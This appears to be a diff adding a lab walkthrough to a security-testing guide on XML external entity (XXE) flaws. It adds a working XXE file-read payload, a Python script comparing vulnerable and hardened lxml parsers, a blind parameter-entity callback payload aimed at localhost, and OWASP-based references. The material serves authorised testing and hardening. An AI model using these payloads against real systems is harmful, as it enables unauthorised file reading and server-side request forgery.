@@ -1345,6 +1345,173 @@ appears in any error.
 | Proof artefact | Proof file content on a page | Agreed value in a callback URL | Agreed value inside an error |
 | Main trap | Reading past the proof file | Quitting before the async parse | Trying to add an unauthorised callback when egress is blocked |
 
+## Worked walkthrough
+
+End-to-end proof on a tester-owned lab parser: a deliberately
+vulnerable configuration resolves an external entity pointing at
+an agreed marker file, then the hardened configuration rejects
+the same document. Both halves run locally; the marker is the
+only file read.
+
+> [!CAUTION]
+> **Authorization gate.** The payload below points at a marker
+> file you create. Against any real target, the proof file, the
+> callback host, and the stop condition come from the scope
+> record first — never a system file as the first probe.
+
+### Step 1 — Create the marker and the payload
+
+```bash
+mkdir -p xxe-lab && cd xxe-lab
+printf 'LAB-XXE-MARKER-7f2c\n' > marker.txt
+cat > payload.xml <<EOF
+<?xml version="1.0"?>
+<!DOCTYPE note [
+  <!ENTITY xxe SYSTEM "file://$PWD/marker.txt">
+]>
+<note><text>&xxe;</text></note>
+EOF
+cat payload.xml
+```
+
+### Step 2 — Vulnerable vs hardened parser, same document
+
+Save as `xxe_lab.py`. It parses the payload twice: once with
+entity resolution enabled (the vulnerable shape), once with the
+hardened settings the OWASP cheat sheet prescribes. Requires
+`lxml`; the flags map to libxml2 parser options.
+
+```python
+import sys
+
+from lxml import etree
+
+def parse(path, hardened):
+    parser = etree.XMLParser(
+        resolve_entities=not hardened,   # expand entities or not
+        no_network=hardened,             # block network access
+        load_dtd=False,                  # never load external DTD
+        dtd_validation=False,
+        huge_tree=False,
+    )
+    tree = etree.parse(path, parser)
+    return "".join(tree.getroot().itertext()).strip()
+
+def main(path):
+    vulnerable = parse(path, hardened=False)
+    print(f"vulnerable parser output: {vulnerable!r}")
+    hardened = parse(path, hardened=True)
+    print(f"hardened parser output:   {hardened!r}")
+    if "LAB-XXE-MARKER" in vulnerable and "LAB-XXE-MARKER" not in hardened:
+        print("PROVEN: external entity resolved only when unhardened")
+        return 0
+    print("NOT PROVEN: check parser build and payload path")
+    return 1
+
+if __name__ == "__main__":
+    sys.exit(main(sys.argv[1]))
+```
+
+```bash
+python3 xxe_lab.py payload.xml
+echo "exit code: $?"
+```
+
+Expected: the vulnerable parse prints the marker text, the
+hardened parse leaves the entity unresolved (`&xxe;`), and the
+script reports `PROVEN`. That pair of outputs is the complete
+in-band proof: same input, configuration is the difference.
+
+### Step 3 — Blind variant shape
+
+When nothing is reflected, resolution is proven with a callback
+to a listener you own, using a parameter entity so the request
+fires during DTD processing even though no content returns:
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE note [
+  <!ENTITY % pe SYSTEM "http://127.0.0.1:8766/ext.dtd">
+  %pe;
+]>
+<note><text>lab</text></note>
+```
+
+Serve `ext.dtd` from the agreed callback host
+(`python3 -m http.server 8766 --bind 127.0.0.1` in the lab) and
+watch its log. Whether the request fires depends on the parser
+build: some libxml2 builds refuse network entities even when
+file entities resolve, which is itself a reportable
+configuration fact — record which schemes resolved, not just
+"XXE yes/no". In an engagement each payload carries a unique
+token in the callback path, and the timestamped callback log is
+the evidence; absence of a callback after a proven in-band
+resolution means network egress or scheme restrictions, not
+absence of the flaw.
+
+### Step 4 — Finding and retest
+
+| Stage | Content |
+|---|---|
+| Evidence | Payload, marker, both parser outputs, callback log |
+| Finding | External entities resolve; local file / SSRF reach proven |
+| Path | Upload XML → parser resolves SYSTEM entity → marker returned |
+
+Retest criterion: after hardening, the identical payload
+produces no marker in-band and no callback out-of-band, while
+legitimate documents still parse.
+
+## Sources & references
+
+Primary specifications, cheat sheets, and parser documentation
+behind this skill. Parser defaults change between versions;
+consult the documentation for the exact build under test.
+
+- OWASP, *XML External Entity Prevention Cheat Sheet* —
+  per-language parser hardening: disable DTDs where possible,
+  else disable external entities and external DTD loading.
+  https://cheatsheetseries.owasp.org/cheatsheets/XML_External_Entity_Prevention_Cheat_Sheet.html
+- OWASP, *Web Security Testing Guide: Testing for XML
+  Injection* (WSTG-INPV-07) — discovery and external-entity test
+  structure.
+  https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/07-Input_Validation_Testing/07-Testing_for_XML_Injection
+- W3C, *Extensible Markup Language (XML) 1.0 (Fifth Edition)* —
+  entity declarations, external parsed entities, and when a
+  processor must or may dereference them (section 4).
+  https://www.w3.org/TR/xml/
+- MITRE, *CWE-611: Improper Restriction of XML External Entity
+  Reference* — the weakness definition findings should cite.
+  https://cwe.mitre.org/data/definitions/611.html
+- Oracle, *Java API for XML Processing (JAXP) Security Guide* —
+  `FEATURE_SECURE_PROCESSING`, access restrictions for external
+  DTD/schema, and per-factory hardening for Java parsers.
+  https://docs.oracle.com/javase/tutorial/jaxp/security.html
+- libxml2 project, *XML parser options* documentation —
+  `XML_PARSE_NOENT`, `XML_PARSE_DTDLOAD`, and `XML_PARSE_NONET`
+  semantics behind the lxml flags used in the walkthrough.
+  https://gnome.pages.gitlab.gnome.org/libxml2/html/libxml-parser.html
+- Python Software Foundation, *xml.etree.ElementTree* and the
+  `defusedxml` guidance it points to — why the standard library
+  parsers are not hardened against entity attacks by default.
+  https://docs.python.org/3/library/xml.html
+- Microsoft, *XML Security* (.NET) documentation —
+  `XmlReaderSettings.DtdProcessing` and `XmlResolver` control
+  for .NET parsers.
+  https://learn.microsoft.com/en-us/dotnet/standard/data/xml/xml-security
+- PHP Group, *libxml* extension documentation —
+  `libxml_disable_entity_loader` history and current
+  `LIBXML_NONET` behaviour for PHP XML functions.
+  https://www.php.net/manual/en/book.libxml.php
+- W3C, *XML Inclusions (XInclude) Version 1.0* — the inclusion
+  mechanism that loads resources independently of DTDs and must
+  be disabled separately.
+  https://www.w3.org/TR/xinclude/
+
+> [!NOTE]
+> Disabling DTDs stops classic XXE but not XInclude, schema
+> fetching, or XSLT external access. The cheat sheet's
+> per-parser table is the checklist; a single flag is not.
+
 ## Self-check
 
 - [ ] Target, scope, permission, callback infrastructure, data
